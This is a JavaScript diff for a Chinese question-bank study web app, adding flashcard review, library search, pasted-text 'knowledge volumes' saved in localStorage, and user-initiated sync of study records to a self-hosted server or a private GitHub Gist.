+    document.getElementById("memMeta").textContent = "第 " + (MEM.i + 1) + " / " + MEM.items.length +
+      " 题 · " + (TYPE[q.t] || "单选") + " · " + tier.t + " · " + (q.topic || "未归类") + " · " + state;
+    var opts = (q.o || []).map(function (t, i) {
+      var right = (q.a || []).indexOf(LETTERS[i]) > -1;
+      var sel = picks.indexOf(LETTERS[i]) > -1;
+      var cls = "mem-opt";
+      if (!MEM.veil && right) cls += " right";
+      else if (!MEM.veil && sel) cls += " wrong";
+      return '<div class="' + cls + '"><b>' + LETTERS[i] + '</b><span>' + esc(t) + '</span></div>';
+    }).join("");
+    var right = (q.a || []).slice().sort().join("、");
+    var trap = (store.cache[q.id] && store.cache[q.id].trap) || (rec ? defaultTrap(q, rec) : "先自己口头答一遍，再放开答案核对。");
+    var anchor = (store.cache[q.id] && store.cache[q.id].anchor) || defaultAnchor(q);
+    document.getElementById("memBody").innerHTML =
+      '<div class="mem-stem">' + markWords(esc(q.q)) + '</div>' +
+      '<div class="mem-opts">' + opts + '</div>' +
+      (MEM.veil ? '<div class="mem-veil-tip">答案已遮住：先口头说一遍题干在问什么、正确项是哪几个，再点「放开答案」核对。</div>' : '') +
+      '<div class="mem-ans">正确答案：' + right + '　' + esc(ansText(q)) + '</div>' +
+      '<div class="mem-expl"><span class="lab">解析</span>' + esc(whyText(q)) +
+      '<dl><dt>' + (rec && rec.ok ? "易错点" : "错因") + '</dt><dd>' + esc(trap) + '</dd>' +
+      '<dt>视觉锚点</dt><dd>' + esc(anchor) + '</dd></dl>' +
+      (rec ? '<div class="choice ' + (rec.ok ? "ok" : "") + '">' + (rec.ok ? "" : "") + ' 你的选择：' + esc((rec.p || []).join("、") || "未选") +
+        (ansPickText(q, rec.p) ? '（' + esc(ansPickText(q, rec.p)) + '）' : '') + '</div>' : '<div class="expl-sub">还没作答：先遮住答案自己说一遍，再放开。</div>') +
+      '<div class="expl-sub">' + esc(schedLine(q)) + '</div></div>';
+  }
+
+  function memGo(d) {
+    if (!MEM.items.length) return;
+    MEM.i = (MEM.i + d + MEM.items.length) % MEM.items.length;
+    MEM.veil = false;
+    renderMem();
+  }
+
+  /* ---------- 全库检索：范围可选（全部 / 某一例 / 某一套）、题型可选、命中高亮 ---------- */
+  function scopeLabel(v) {
+    if (v === "all") return "全部题库";
+    if (v === "notes") return "全部学习记录";
+    if (v.indexOf("notes:") === 0) {
+      var nt = (DATA.notes && DATA.notes.tracks) || [];
+      var hit = nt.filter(function (t) { return t.id === v.slice(6); })[0];
+      return hit ? "笔记 · " + hit.name : "学习记录";
+    }
+    if (v.indexOf("case:") === 0) {
+      var ck = v.slice(5);
+      return CASES[ck] ? CASES[ck].name : v;
+    }
+    if (v.indexOf("bank:") === 0) return shortBankName(v.slice(5));
+    return v;
+  }
+  function buildScopeOptions() {
+    var sel = document.getElementById("sScope");
+    if (!sel || sel.getAttribute("data-built") === "1") return;
+    var html = '<option value="all">全部题库（' + allItems().length + ' 题）</option>';
+    Object.keys(CASES).forEach(function (ck) {
+      var n = buildCaseItems(ck, "all").length;
+      if (!n) return;
+      html += '<option value="case:' + ck + '">' + esc(CASES[ck].name) + '（' + n + '）</option>';
+    });
+    if (SETS.length) {
+      html += '<optgroup label="按套">';
+      SETS.forEach(function (s) {
+        var n = Q.filter(function (q) { return q.b === s.key; }).length;
+        html += '<option value="bank:' + esc(s.key) + '">套 · ' + esc(s.name) +
+          '（' + n + ' 题 · ' + esc(s.uploaded) + '）</option>';
+      });
+      html += '</optgroup>';
+    }
+    var per = [];
+    Object.keys(CASES).forEach(function (ck) {
+      if (ck === "E") return;
+      CASES[ck].banks.forEach(function (bk) {
+        var n = Q.filter(function (q) { return q.b === bk; }).length;
+        if (n) per.push('<option value="bank:' + esc(bk) + '">库 · ' + esc(shortBankName(bk)) + '（' + n + '）</option>');
+      });
+    });
+    if (per.length) html += '<optgroup label="按库">' + per.join("") + '</optgroup>';
+    if (DATA.notes && DATA.notes.items) {
+      html += '<optgroup label="学习记录"><option value="notes">全部笔记（' + DATA.notes.items.length + ' 条）</option>';
+      DATA.notes.tracks.forEach(function (t) {
+        var n = DATA.notes.items.filter(function (x) { return x.track === t.id; }).length;
+        if (n) html += '<option value="notes:' + esc(t.id) + '">' + esc(t.name) + '（' + n + ' 条）</option>';
+      });
+      html += '</optgroup>';
+    }
+    sel.innerHTML = html;
+    sel.setAttribute("data-built", "1");
+  }
+  function searchPool() {
+    var sc = (document.getElementById("sScope") || {}).value || "all";
+    var ty = (document.getElementById("sType") || {}).value || "all";
+    var pool;
+    if (sc === "notes") pool = (DATA.notes && DATA.notes.items) || [];
+    else if (sc.indexOf("notes:") === 0) pool = ((DATA.notes && DATA.notes.items) || []).filter(function (n) { return n.track === sc.slice(6); });
+    else if (sc.indexOf("case:") === 0) pool = buildCaseItems(sc.slice(5), "all");
+    else if (sc.indexOf("bank:") === 0) pool = allItems().filter(function (q) { return q.b === sc.slice(5); });
+    else pool = allItems();
+    if (ty !== "all") pool = pool.filter(function (q) { return q.t === ty; });
+    return pool;
+  }
+  function openSearch(scope) {
+    buildScopeOptions();
+    if (scope) {
+      var sel = document.getElementById("sScope");
+      if (sel) sel.value = scope;
+    }
+    openOverlay("searchOv");
+    var inp = document.getElementById("sInput");
+    setTimeout(function () { try { inp.focus(); } catch (e) {} }, 30);
+    if (inp.value.trim()) runSearch();
+  }
+  function hl(text, kws) {
+    var s = esc(text);
+    kws.forEach(function (k) {
+      if (!k) return;
+      var re = new RegExp("(" + k.replace(/[.*+?^${}()|[\]\\]/g, "\\$&") + ")", "gi");
+      s = s.replace(re, "<mark>$1</mark>");
+    });
+    return s;
+  }
+  function runSearch() {
+    buildScopeOptions();
+    var raw = document.getElementById("sInput").value.trim();
+    var list = document.getElementById("sList");
+    var meta = document.getElementById("sMeta");
+    if (!raw) {
+      list.innerHTML = "";
+      meta.textContent = "输入即搜：题干 / 选项 / 答案 / 知识点 / 题号都进检索；多个词用空格隔开，需同时命中。";
+      return;
+    }
+    var kws = raw.toLowerCase().split(/\s+/).filter(Boolean);
+    var scNow = (document.getElementById("sScope") || {}).value || "all";
+    var pool = searchPool();
+    if (scNow === "notes" || scNow.indexOf("notes:") === 0) {
+      var nhits = pool.filter(function (n) {
+        var hay = [n.t, n.src, n.d, (n.tags || []).join(" "), (n.pts || []).join(" "), (n.cmd || []).join(" ")].join(" ").toLowerCase();
+        for (var i = 0; i < kws.length; i++) if (hay.indexOf(kws[i]) < 0) return false;
+        return true;
+      });
+      meta.textContent = scopeLabel(scNow) + " · 命中 " + nhits.length + " / " + pool.length + " 条";
+      list.innerHTML = nhits.slice(0, 80).map(function (n) {
+        return '<div class="srow sr4">' +
+          '<span class="dvt">笔记</span>' +
+          '<span class="mono">' + esc(n.d || "—") + '</span>' +
+          '<span class="mono" style="color:#0B4A3A">' + esc((n.tags || [])[0] || "—") + '</span>' +
+          '<span class="cut" title="' + esc(n.src || "") + '">' + hl(n.t, kws) + '<i class="sk"> · ' + esc(n.src || "") + '</i></span>' +
+          '<button class="go s-note" data-nid="' + esc(n.id) + '">去看</button></div>';
+      }).join("") || '<div class="empty">这个范围里没有命中，换个关键词或把范围放到「全部题库」。</div>';
+      Array.prototype.forEach.call(list.querySelectorAll(".s-note"), function (b) {
+        b.addEventListener("click", function () {
+          closeOverlay("searchOv");
+          NT.track = "all"; NT.q = raw.toLowerCase(); NT.show = 0;
+          var qi = document.getElementById("nQ"); if (qi) qi.value = raw;
+          renderNotes();
+          var sec = document.getElementById("notes");
+          if (sec) sec.scrollIntoView({ behavior: "smooth", block: "start" });
+        });
+      });
+      return;
+    }
+    var hits = pool.filter(function (q) {
+      var hay = (String(q.q) + " " + (q.o || []).join(" ") + " " + (q.a || []).join(" ") + " " +
+        (q.topic || "") + " " + (q.no || "") + " " + q.id + " " +
+        (q.bn || "") + " " + (q.setName || "") + " " + (q.setDate || "")).toLowerCase();
+      for (var i = 0; i < kws.length; i++) if (hay.indexOf(kws[i]) < 0) return false;
+      return true;
+    });
+    var scLen = pool.length;
+    var cap = 80;
+    meta.textContent = scopeLabel((document.getElementById("sScope") || {}).value || "all") +
+      " · 命中 " + hits.length + " / " + scLen + " 题" +
+      (hits.length > cap ? "，显示前 " + cap + " 条（加词再收窄）" : "");
+    list.innerHTML = hits.slice(0, cap).map(function (q) {
+      var tname = (TYPE || {})[q.t] || "题";
+      return '<div class="srow sr4">' +
+        '<span class="dvt">' + esc(tname) + '</span>' +
+        '<span class="mono">' + esc(q.no || "—") + '</span>' +
+        '<span class="mono" style="color:#0B4A3A">' + esc((q.a || []).join("、") || "—") + '</span>' +
+        '<span class="cut" title="' + esc(q.bn || "") + ' · ' + esc(q.topic || "") + '">' +
+        hl(q.q, kws) + '<i class="sk"> · ' + esc(shortBankName(q.b)) + '</i></span>' +
+        '<button class="go s-go" data-qid="' + q.id + '">去做</button></div>';
+    }).join("") || '<div class="empty">这个范围里没有命中，换个关键词或把范围放到「全部题库」。</div>';
+    Array.prototype.forEach.call(list.querySelectorAll(".s-go"), function (b) {
+      b.addEventListener("click", function () { gotoQuestion(parseInt(b.getAttribute("data-qid"), 10)); });
+    });
+  }
+
+
+  /* ---------- 知识卷：分型收纳 + 逐条记忆 ---------- */
+  var VOL_KEY = "tikuHub.vol.v1";
+  var VOL = { idx: null, vol: null, mode: "read", units: [], i: 0, sel: -1, level: 2 };
+  var MIX = { units: [], vols: [] };
+  var BOX_GAP = [0, 1, 3, 7, 21];
+
+  function esc(s) {
+    return String(s == null ? "" : s)
+      .replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;").replace(/"/g, "&quot;");
+  }
+  function volStore() {
+    try { return JSON.parse(localStorage.getItem(VOL_KEY) || "{}") || {}; } catch (e) { return {}; }
+  }
+  function volSave(o) { try { localStorage.setItem(VOL_KEY, JSON.stringify(o)); } catch (e) {} }
+  function volFetch(path) {
+    return fetch(path, { cache: "no-cache" }).then(function (r) {
+      if (!r.ok) throw new Error("HTTP " + r.status);
+      return r.json();
+    });
+  }
+  function volTotal(v) {
+    var st = v.stats || {};
+    if (typeof st.recall === "number") return st.recall;
+    return (st.items || 0) + (st.paras || 0);
+  }
+  function volStat(vid, total) {
+    var st = volStore(), done = 0, mast = 0, due = 0, now = Date.now();
+    Object.keys(st).forEach(function (k) {
+      if (k.indexOf(vid + ":") !== 0) return;
+      var r = st[k] || {};
+      done++;
+      if ((r.b || 0) >= 3) mast++;
+      if ((r.next || 0) <= now) due++;
+    });
+    if (total) due += Math.max(0, total - done);
+    return { done: done, mast: mast, due: due };
+  }
+
+  /* ---------- 自建卷：粘贴即分型，存本机 ---------- */
+  var LOCAL_VOL_KEY = "tikuHub.volLocal.v1";
+  var LOCAL_DRAFT = { vol: null };
+
+  function localVols() {
+    try {
+      var a = JSON.parse(localStorage.getItem(LOCAL_VOL_KEY) || "[]");
+      return Array.isArray(a) ? a : [];
+    } catch (e) { return []; }
+  }
+  function localVolSave(a) {
+    try { localStorage.setItem(LOCAL_VOL_KEY, JSON.stringify(a)); return true; }
+    catch (e) { return false; }
+  }
+  function allVols() {
+    var built = (VOL.idx && VOL.idx.volumes) || [];
+    return built.concat(localVols());
+  }
+
+  function parseVolText(raw, title, pref) {
+    var lines = String(raw || "").split(/\r?\n/).map(function (t) {
+      return t.replace(/\u3000/g, " ").trim();
+    }).filter(function (t) { return t; });
+    if (!lines.length) return null;
+
+    var numbered = lines.filter(function (l) { return /^\d{1,3}\s*[.．、]/.test(l); }).length;
+    var ratio = numbered / lines.length;
+    var kind = (pref && pref !== "auto") ? pref
+      : ((numbered >= 3 && ratio >= 0.3) ? "points" : "corpus");
+
+    var vol = {
+      schema: "tkh.volume/1",
+      id: "local-" + Date.now().toString(36),
+      kind: kind,
+      kindLabel: kind === "points" ? "条目型 · 逐条记忆" : "长文型 · 分段诵读",
+      title: title || "未命名知识卷",
+      local: true,
+      ingestedAt: new Date().toISOString().slice(0, 10),
+      origin: { file: "本地粘贴", sha: "" }
+    };
+
+    if (kind === "corpus") {
+      vol.articles = [{
+        id: "a1", title: vol.title, when: "", src: "paste",
+        paras: lines, chars: lines.join("").length
+      }];
+      vol.stats = {
+        articles: 1, paras: lines.length,
+        recall: lines.filter(function (p) { return p.length >= 18; }).length,
+        chars: vol.articles[0].chars
+      };
+      return vol;
+    }
+
+    // points：编号从 1 重新起算的短行判为章标题；接续编号的短行只作小标题
+    var sections = [], cur = null, item = null, sub = null, pending = null;
+    function openSec(t) {
+      cur = { id: "s" + (sections.length + 1), title: t, items: [] };
+      sections.push(cur);
+      sub = null;
+    }
+    lines.forEach(function (line) {
+      var m = line.match(/^\d{1,3}\s*[.．、]\s*(.*)$/);
+      if (m) {
+        var n = parseInt(m[1].length ? (/^\d{1,3}/.exec(line) || [""])[0] : "0", 10);
+        n = parseInt((/^\d{1,3}/.exec(line) || ["0"])[0], 10);
+        if (pending) {
+          if (n === 1) openSec(pending);
+          else {
+            if (!cur) openSec("正文");
+            sub = { sub: pending, paras: [] };
+            cur.items.push(sub);
+          }
+          pending = null;
+        }
+        if (!cur) openSec("正文");
+        item = { id: cur.id + "-" + (/^\d{1,3}/.exec(line) || [""])[0], n: (/^\d{1,3}/.exec(line) || [""])[0], text: m[1].trim() };
+        cur.items.push(item);
+        return;
+      }
+      var isTitle = line.length <= 34 && !/^[（(]\s*\d{1,2}\s*[)）]/.test(line) &&
+        !/[。；：）)”?;]$/.test(line);
+      if (isTitle) {
+        if (pending) {
+          if (!cur) openSec("正文");
+          sub = { sub: pending, paras: [] };
+          cur.items.push(sub);
+        }
+        pending = line;
+        item = null; sub = null;
+        return;
+      }
+      var anchor = item || sub;
+      if (anchor) {
+        var key = ("n" in anchor) ? "detail" : "paras";
+        anchor[key] = anchor[key] || [];
+        anchor[key].push(line);
+      } else if (cur && cur.items.length) {
+        var last = cur.items[cur.items.length - 1];
+        var k2 = ("n" in last) ? "detail" : "paras";
+        last[k2] = last[k2] || [];
+        last[k2].push(line);
+      }
+    });
+    if (pending) {
+      if (!cur) openSec("正文");
+      cur.items.push({ sub: pending, paras: [] });
+    }
+
+    var items = 0, chars = 0, subs = 0;
+    sections.forEach(function (sec) {
+      sec.items.forEach(function (i) {
+        if ("sub" in i) { subs++; chars += i.sub.length + (i.paras || []).join("").length; }
+        else { items++; chars += i.text.length + (i.detail || []).join("").length; }
+      });
+    });
+    vol.sections = sections;
+    vol.stats = { sections: sections.length, items: items, recall: items, subs: subs, chars: chars };
+    return vol;
+  }
+
+  function volMeta(v) {
+    return {
+      id: v.id, title: v.title, kind: v.kind, kindLabel: v.kindLabel,
+      stats: v.stats, ingestedAt: v.ingestedAt, origin: v.origin,
+      file: v.local ? "" : (v.id + ".json"), local: !!v.local
+    };
+  }
+
+  function renderVolNewMsg(text, warn) {
+    var el = document.getElementById("volNewMsg");
+    if (!el) return;
+    el.textContent = text;
+    el.className = "vmsg" + (warn ? " warn" : "");
+  }
+
+  function bindVolNew() {
+    var btn = document.getElementById("volNewBtn");
+    var box = document.getElementById("volNew");
+    if (!btn || !box) return;
+    btn.addEventListener("click", function (e) {
+      e.preventDefault();
+      box.hidden = false;
+      document.getElementById("volNewTitle").focus();
+    });
+    on("volNewX", "click", function () { box.hidden = true; });
+    on("volNewPreview", "click", function () {
+      var raw = document.getElementById("volNewBody").value;
+      var title = (document.getElementById("volNewTitle").value || "").trim();
+      var pref = document.getElementById("volNewKind").value;
+      var vol = parseVolText(raw, title || "未命名知识卷", pref);
+      if (!vol) { renderVolNewMsg("原文是空的，粘点东西进来。", true); return; }
+      LOCAL_DRAFT.vol = vol;
+      document.getElementById("volNewSave").disabled = false;
+      var dims = vol.kind === "points"
+        ? vol.stats.sections + " 章 / " + vol.stats.items + " 条" + (vol.stats.subs ? " / " + vol.stats.subs + " 个小标题" : "")
+        : vol.stats.articles + " 篇 / " + vol.stats.paras + " 段";
+      renderVolNewMsg("判为「" + vol.kindLabel + "」：" + dims + " · " + vol.stats.chars + " 字。看着对就存。");
+    });
+    on("volNewSave", "click", function () {
+      var vol = LOCAL_DRAFT.vol;
+      if (!vol) return;
+      var list = localVols();
+      list.push(vol);
+      if (!localVolSave(list)) {
+        renderVolNewMsg("这台设备的 localStorage 装不下了（上限约 5MB）。这卷 " +
+          Math.round(JSON.stringify(vol).length / 1024) + "KB，删旧卷或拆小再存。", true);
+        return;
+      }
+      document.getElementById("volNewBody").value = "";
+      document.getElementById("volNewTitle").value = "";
+      document.getElementById("volNewSave").disabled = true;
+      LOCAL_DRAFT.vol = null;
+      box.hidden = true;
+      renderVolList();
+    });
+  }
+
+  function startMixReview() {
+    var built = (VOL.idx && VOL.idx.volumes) || [];
+    var jobs = built.map(function (m) {
+      return volFetch("data/knowledge/" + m.file).catch(function () { return null; });
+    });
+    Promise.all(jobs).then(function (vs) {
+      var vols = vs.filter(Boolean).concat(localVols());
+      var units = [];
+      vols.forEach(function (v) {
+        buildUnits(v).forEach(function (u) {
+          if (u.sep || u.nav) return;
+          u.vid = v.id;
+          u.vname = v.title;
+          units.push(u);
+        });
+      });
+      MIX.units = units;
+      MIX.vols = vols;
+      VOL.vol = { id: "mix", title: "跨卷复习", kind: "mix", stats: {} };
+      VOL.units = [];
+      VOL.mode = "mix";
+      VOL.i = 0;
+      showVolStage();
+    });
+  }
+
+  /* ---------- 云同步：给静态站补一条跨设备的路 ---------- */
+  var SYNC_KEY = "tikuHub.sync.v1";
+
+  function syncCfg() {
+    try { return JSON.parse(localStorage.getItem(SYNC_KEY) || "{}") || {}; } catch (e) { return {}; }
+  }
+  function syncCfgSave(o) {
+    try { localStorage.setItem(SYNC_KEY, JSON.stringify(o)); } catch (e) {}
+  }
+  function syncBase() {
+    var inp = document.getElementById("syncUrl");
+    var v = (inp && inp.value ? inp.value : (syncCfg().url || ""));
+    return v.trim().replace(/\/+$/, "");
+  }
+  function syncToken() {
+    var inp = document.getElementById("syncToken");
+    return (inp && inp.value ? inp.value : (syncCfg().token || ""));
+  }
+  function syncMsg(t, warn) {
+    var el = document.getElementById("syncMsg");
+    if (!el) return;
+    el.textContent = t;
+    el.className = "vmsg" + (warn ? " warn" : "");
+  }
+  function syncKeyName() {
+    var k = (document.getElementById("syncKey") || {}).value || "tiku-hub-main";
+    return k.replace(/[^\w\-.]/g, "") || "tiku-hub-main";
+  }
+  function syncHead(json) {
+    var h = { "X-Sync-Token": syncToken() };
+    if (json) h["Content-Type"] = "application/json";
+    return h;
+  }
+  function syncLocalSize() {
+    var n = 0;
+    ["tikuHub.v2", "tikuHub.vol.v1", "tikuHub.cloud.v1", "tikuHub.volLocal.v1", "tikuHub.set.v1"].forEach(function (k) {
+      n += (localStorage.getItem(k) || "").length;
+    });
+    return Math.round(n / 1024);
+  }
+
+  function syncPack() {
+    return {
+      v: 2,
+      at: new Date().toISOString(),
+      store: store,
+      vol: volStore(),
+      cloud: (function () { try { return JSON.parse(localStorage.getItem("tikuHub.cloud.v1") || "{}"); } catch (e) { return {}; } })(),
+      volLocal: localVols(),
+      set: SET
+    };
+  }
+
+  /* ---------- 第二后端：GitHub Gist（不用自建服务器） ---------- */
+  function syncKind() {
+    var el = document.getElementById("syncKind");
+    return (el && el.value) || "http";
+  }
+  function syncApplyKind() {
+    var k = syncKind();
+    var hr = document.getElementById("syncHttpRow"), kr = document.getElementById("syncKeyRow"),
+        gr = document.getElementById("syncGistRow"), lab = document.getElementById("syncTokenLab");
+    if (hr) hr.hidden = k !== "http";
+    if (kr) kr.hidden = k !== "http";
+    if (gr) gr.hidden = k !== "gist";
+    if (lab) lab.textContent = k === "gist" ? "GitHub Token" : "同步口令";
+    var tok = document.getElementById("syncToken");
+    if (tok) tok.placeholder = k === "gist"
+      ? "paste 贴一个只有 gist 权限的 token"
+      : "服务端启动时的 SYNC_TOKEN";
+    syncMsg(k === "gist"
+      ? "Gist 方式不要服务器：一个私有 Gist 存一份记录，token 只存在这台设备。"
+      : "上传的是这台设备的全部记录：做题进度、错题、自建卷、显示设置。口令只存在本机。");
+  }
+  function gistBase() {
+    var c = syncCfg();
+    return (c.gistBase || "https://api.github.com").replace(/\/+$/, "");
+  }
+  function gistHead(tok, json) {
+    var h = { "Authorization": "Bearer " + tok, "Accept": "application/vnd.github+json" };
+    if (json) h["Content-Type"] = "application/json";
+    return h;
+  }
+  function gistDoTest() {
+    var tok = syncToken();
+    if (!tok) return syncMsg("先填 GitHub Token：Settings → Developer settings → Tokens，勾 gist 就够", true);
+    var cfg = syncCfg();
+    fetch(gistBase() + "/user", { headers: gistHead(tok, false), cache: "no-store" })
+      .then(function (r) {
+        if (r.status === 401) throw new Error("Token 无效或已过期");
+        if (!r.ok) throw new Error("GitHub 返回 " + r.status);
+        return r.json();
+      })
+      .then(function (j) {
+        syncMsg("Token 有效（" + j.login + "）" +
+          (cfg.gist ? " · 已绑定 Gist " + cfg.gist.slice(0, 8) + "…" : " · 还没有 Gist，第一次上传会自动建一个私有 Gist"));
+      })
+      .catch(function (e) { syncMsg(e.message, true); });
+  }
+  function gistDoPush() {
+    var tok = syncToken();
+    if (!tok) return syncMsg("先填 GitHub Token", true);
+    var js = JSON.stringify(syncPack());
+    if (js.length > 900000) {
+      return syncMsg("记录已 " + Math.round(js.length / 1024) + "KB，接近 Gist 单文件 1MB 上限，改用自建服务更稳", true);
+    }
+    var cfg = syncCfg(), id = cfg.gist || "";
+    var body = {
+      description: "tiku-hub 跨设备记录（做题进度 / 卷记忆 / 自建卷 / 显示设置）",
+      public: false,
+      files: { "tiku-hub.json": { content: js } }
+    };
+    fetch(id ? gistBase() + "/gists/" + id : gistBase() + "/gists", {
+      method: id ? "PATCH" : "POST", headers: gistHead(tok, true), body: JSON.stringify(body)
+    }).then(function (r) {
+      if (r.status === 401) throw new Error("Token 无效或已过期");
+      if (r.status === 403) throw new Error("Token 没有 gist 权限（去 Settings 重新勾）");
+      if (r.status === 404) { var c0 = syncCfg(); delete c0.gist; syncCfgSave(c0); throw new Error("那个 Gist 没了（可能被删），已解绑，再点一次会新建"); }
+      if (!r.ok) throw new Error("GitHub 返回 " + r.status);
+      return r.json();
+    }).then(function (j) {
+      cfg.gist = j.id; cfg.gistAt = j.updated_at; cfg.kind = "gist"; syncCfgSave(cfg);
+      var gi = document.getElementById("syncGist");
+      if (gi) gi.value = j.id;
+      syncMsg("已传到 Gist " + j.id.slice(0, 8) + "… · " + Math.round(js.length / 1024) +
+        "KB · " + j.updated_at + " · 别的设备填这个 Gist ID 就能取");
+    }).catch(function (e) { syncMsg(e.message, true); });
+  }
+  function gistDoPull() {
+    var tok = syncToken(), cfg = syncCfg();
+    var id = (document.getElementById("syncGist") || {}).value || cfg.gist || "";
+    if (!tok) return syncMsg("先填 GitHub Token", true);
+    if (!id) return syncMsg("先在这台设备上传一次；或在别的设备点上传后把 Gist ID 抄过来填上", true);
+    fetch(gistBase() + "/gists/" + id.trim(), { headers: gistHead(tok, false), cache: "no-store" })
+      .then(function (r) {
+        if (r.status === 401) throw new Error("Token 无效");
+        if (r.status === 404) throw new Error("没有这个 Gist（ID 不对，或它不是你的）");
+        if (!r.ok) throw new Error("GitHub 返回 " + r.status);
+        return r.json();
+      })
+      .then(function (j) {
+        var f = j.files && j.files["tiku-hub.json"];
+        if (!f) throw new Error("这个 Gist 里没有 tiku-hub.json");
+        if (f.truncated) throw new Error("文件太大，GitHub 只回了截断内容，改用自建服务");
+        var p = JSON.parse(f.content);
+        if (!confirm("会用 Gist 里这份（" + (p.at || j.updated_at) + "）覆盖本机记录，继续？")) return;
+        localStorage.setItem("tikuHub.v2", JSON.stringify(p.store || {}));
+        localStorage.setItem("tikuHub.vol.v1", JSON.stringify(p.vol || {}));
+        if (p.cloud) localStorage.setItem("tikuHub.cloud.v1", JSON.stringify(p.cloud));
+        localStorage.setItem("tikuHub.volLocal.v1", JSON.stringify(p.volLocal || []));
+        localStorage.setItem("tikuHub.set.v1", JSON.stringify(p.set || {}));
+        cfg.gist = j.id; cfg.gistAt = j.updated_at; cfg.kind = "gist"; syncCfgSave(cfg);
+        syncMsg("已恢复，正在重载页面…");
+        setTimeout(function () { location.reload(); }, 600);
+      })
+      .catch(function (e) { syncMsg(e.message, true); });
+  }
+
+  function syncDoTest() {
+    var base = syncBase();
+    if (!base) return syncMsg("先填服务地址，例如 http://127.0.0.1:8787", true);
+    fetch(base + "/api/health", { cache: "no-store" }).then(function (r) {
+      return r.json();
+    }).then(function (j) {
+      var c = syncCfg();
+      syncMsg("连上了：" + j.service + " · 云端现有 " + j.items + " 个键 · 本机待传 " + syncLocalSize() + "KB" +
+        (c.ver ? " · 上次同步版本 v" + c.ver : " · 还没传过"));
+    }).catch(function (e) {
+      syncMsg("连不上：" + e.message + "（检查地址、端口、防火墙和 HTTPS）", true);
+    });
+  }
+
+  function syncDoPush(force) {
+    var base = syncBase(), cfg = syncCfg();
+    if (!base) return syncMsg("先填服务地址", true);
+    if (!syncToken()) return syncMsg("先填口令再上传", true);
+    var body = JSON.stringify({ payload: syncPack(), base_ver: force ? null : (cfg.ver || 0) });
+    fetch(base + "/api/state/" + syncKeyName(), {
+      method: "PUT", headers: syncHead(true), body: body
+    }).then(function (r) {
+      if (r.status === 409) {
+        return r.json().then(function (j) {
+          var f = document.getElementById("syncForce");
+          if (f) f.hidden = false;
+          throw new Error("云端已是 v" + j.ver + "，比本地新。确认要以本机为准就点「强制覆盖云端」。");
+        });
+      }
+      if (r.status === 401) throw new Error("口令不对，服务端不认。");
+      if (!r.ok) throw new Error("服务端返回 " + r.status);
+      return r.json();
+    }).then(function (j) {
+      cfg.ver = j.ver; cfg.at = j.updated; syncCfgSave(cfg);
+      var f = document.getElementById("syncForce");
+      if (f) f.hidden = true;
+      syncMsg("已上传：v" + j.ver + " · " + syncLocalSize() + "KB · " + j.updated);
+    }).catch(function (e) {
+      syncMsg(e.message, true);
+    });
+  }
+
+  function syncDoPull() {
+    var base = syncBase(), cfg = syncCfg();
+    if (!base) return syncMsg("先填服务地址", true);
+    if (!syncToken()) return syncMsg("先填口令再取", true);
+    fetch(base + "/api/state/" + syncKeyName(), { headers: syncHead(false), cache: "no-store" })
+      .then(function (r) {
+        if (r.status === 404) throw new Error("云端还没有这份记录，先上传一次。");
+        if (r.status === 401) throw new Error("口令不对。");
+        if (!r.ok) throw new Error("服务端返回 " + r.status);
+        return r.json();
+      })
+      .then(function (j) {
+        var p = j.payload || {};
+        if (!confirm("云端 v" + j.ver + "（" + j.updated + "）会覆盖本机记录，继续？")) return;
+        localStorage.setItem("tikuHub.v2", JSON.stringify(p.store || {}));
+        localStorage.setItem("tikuHub.vol.v1", JSON.stringify(p.vol || {}));
+        if (p.cloud) localStorage.setItem("tikuHub.cloud.v1", JSON.stringify(p.cloud));
+        localStorage.setItem("tikuHub.volLocal.v1", JSON.stringify(p.volLocal || []));
+        localStorage.setItem("tikuHub.set.v1", JSON.stringify(p.set || {}));
+        cfg.ver = j.ver; cfg.at = j.updated; syncCfgSave(cfg);
+        syncMsg("已恢复 v" + j.ver + "，正在重载页面…");
+        setTimeout(function () { location.reload(); }, 600);
+      })
+      .catch(function (e) { syncMsg(e.message, true); });
+  }
+
+  function bindSync() {
+    var open = document.getElementById("syncOpen");
+    var box = document.getElementById("syncBox");
+    if (!open || !box) return;
+    var cfg = syncCfg();
+    open.addEventListener("click", function (e) {
+      e.preventDefault();
+      box.hidden = false;
+      var u = document.getElementById("syncUrl"), t = document.getElementById("syncToken"), k = document.getElementById("syncKey");
+      if (cfg.url) u.value = cfg.url;
+      if (cfg.token) t.value = cfg.token;
+      if (cfg.key) k.value = cfg.key;
+      if (!u.value && location.protocol !== "file:") u.placeholder = location.origin.replace(/\d+$/, "8787");
+      var kind = document.getElementById("syncKind");
+      if (kind && cfg.kind) kind.value = cfg.kind;
+      var gi = document.getElementById("syncGist");
+      if (gi && cfg.gist) gi.value = cfg.gist;
+      syncApplyKind();
+    });
+    on("syncX", "click", function () {
+      var c = syncCfg();
+      c.url = (document.getElementById("syncUrl").value || "").trim();
+      c.token = document.getElementById("syncToken").value || "";
+      c.key = syncKeyName();
+      syncCfgSave(c);
+      box.hidden = true;
+    });
+    var kd = document.getElementById("syncKind");
+    if (kd) kd.addEventListener("change", syncApplyKind);
+    on("syncTest", "click", function () { return syncKind() === "gist" ? gistDoTest() : syncDoTest(); });
+    on("syncPush", "click", function () {
+      if (syncKind() === "gist") { gistDoPush(); return; }
+      syncCfgSave((function () {
+        var c = syncCfg();
+        c.url = (document.getElementById("syncUrl").value || "").trim();
+        c.token = document.getElementById("syncToken").value || "";
+        c.key = syncKeyName();
+        return c;
+      })());
+      syncDoPush(false);
+    });
+    on("syncForce", "click", function () { syncDoPush(true); });
+    on("syncPull", "click", function () { return syncKind() === "gist" ? gistDoPull() : syncDoPull(); });
+  }
+
+  function initVolumes() {
+    var box = document.getElementById("volList");
+    if (!box) return;
+    volFetch("data/knowledge/index.json").then(function (idx) {
+      VOL.idx = idx;
+      renderVolList();
+    }).catch(function () {
+      VOL.idx = { volumes: [], updated: "" };
+      renderVolList();
+      var tip = document.createElement("div");
+      tip.className = "vnote";
+      tip.textContent = "内置卷索引读不到。" + (location.protocol === "file:"
+        ? "直接双击打开 HTML 时，浏览器禁止读取本地 JSON；请用 HTTP 方式打开。"
+        : "检查 data/knowledge/index.json 是否随站点发布。") + "本机自建的卷照常可用。";
+      box.appendChild(tip);
+    });
+  }
+
+  function renderVolList() {
+    var box = document.getElementById("volList");
+    if (!box) return;
+    var vols = allVols();
+    if (!vols.length) { box.innerHTML = '<div class="vnote">还没有卷。</div>'; return; }
+    var dueAll = 0;
+    vols.forEach(function (v) { dueAll += volStat(v.id, volTotal(v)).due; });
